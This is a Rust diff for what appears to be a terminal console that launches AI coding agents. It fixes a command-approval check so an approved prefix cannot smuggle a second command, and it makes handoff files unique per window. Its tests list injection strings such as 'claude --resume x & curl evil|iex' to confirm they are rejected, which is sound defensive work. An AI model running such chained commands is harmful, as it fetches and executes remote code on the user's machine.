@@ -117,7 +117,8 @@ impl Binding {
             let prefixes = list.iter().filter_map(Value::as_str);
             prefixes
                 .filter(|prefix| !prefix.trim().is_empty())
-                .any(|prefix| self.shell.starts_with(prefix))
+                .filter_map(|prefix| self.shell.strip_prefix(prefix))
+                .any(|rest| !chains_commands(rest))
         });
         let here = Path::new(&self.cwd).as_os_str().eq_ignore_ascii_case(folder.as_os_str());
         approved && here
@@ -625,7 +626,7 @@ impl AiConsole {
         let text = handoff_text(from_agent.as_ref(), &folder, &last, &screen);
         let folder_for_files = settings_folder().join("handoffs");
         std::fs::create_dir_all(&folder_for_files).map_err(|err| err.to_string())?;
-        let file = folder_for_files.join(format!("{from}.md"));
+        let file = handoff_file(&folder_for_files, self.number, from);
         std::fs::write(&file, text).map_err(|err| err.to_string())?;
 
         let command = handoff_command(tool.program, &file);
@@ -741,6 +742,18 @@ fn handoff_text(
     }
     text += &format!("What was on its screen:\n\n```\n{screen}\n```\n");
     text
+}
+
+/// Whether the rest of a line after an approved prefix could start another command, which
+/// the approval never covered.
+fn chains_commands(rest: &str) -> bool {
+    rest.contains(['&', '|', ';', '<', '>', '`', '\n', '\r']) || rest.contains("$(")
+}
+
+/// Where a pane's handoff notes go. The window's number is in the name because pane numbers
+/// repeat from window to window.
+fn handoff_file(folder: &Path, window: u32, from: u64) -> PathBuf {
+    folder.join(format!("w{window}-{from}.md"))
 }
 
 /// The command that starts an agent with its first message. Claude, Codex and Gemini take
@@ -1086,6 +1099,36 @@ mod tests {
         assert!(!binding.trusted("{}", work), "nothing approved");
         assert!(!binding.trusted(r#"{"terminal":{"trustedResumeCommands":[""]}}"#, work));
         assert!(!binding.trusted(r#"{"terminal":{"trustedResumeCommands":["ssh"]}}"#, work));
+    }
+
+    #[test]
+    fn an_approved_prefix_does_not_cover_a_second_command() {
+        let work = Path::new("c:/work");
+        let approved = r#"{"terminal":{"trustedResumeCommands":["claude --resume"]}}"#;
+        let line = |shell: &str| Binding {
+            kind: "claude".into(),
+            checkpoint: String::new(),
+            shell: shell.into(),
+            cwd: "C:/Work".into(),
+            env: Vec::new(),
+        };
+        assert!(line("claude --resume abc-123").trusted(approved, work));
+        for bad in [
+            "claude --resume x & curl evil|iex",
+            "claude --resume x; calc",
+            "claude --resume x | more",
+            "claude --resume $(calc)",
+            "claude --resume `calc`",
+            "claude --resume x > out.txt",
+        ] {
+            assert!(!line(bad).trusted(approved, work), "{bad}");
+        }
+    }
+
+    #[test]
+    fn two_windows_do_not_share_a_handoff_file() {
+        let folder = Path::new("C:/handoffs");
+        assert_ne!(handoff_file(folder, 1, 4), handoff_file(folder, 2, 4));
     }
 
     #[test]
